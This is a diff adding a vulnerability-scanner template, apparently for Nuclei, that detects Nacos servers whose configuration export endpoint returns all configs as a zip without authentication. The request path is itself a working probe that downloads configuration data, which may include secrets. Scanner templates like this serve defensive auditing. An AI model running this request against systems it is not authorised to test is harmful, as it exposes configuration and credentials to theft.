@@ -1,0 +1,23 @@
+id: nacos-info-leak
+info:
+  name: Nacos - Information Disclosure
+  severity: high
+  tags:
+  - nacos
+  - tech
+  - config
+  - exposure
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/v1/cs/configs?export=true&group=&tenant=&appName=&ids=&dataId='
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(body, "PK")
+    - contains(content_type, "application/octet-stream")
+    - regex("attachment;filename=(.*).zip", content_disposition)
+    - status_code == 200
+    condition: and
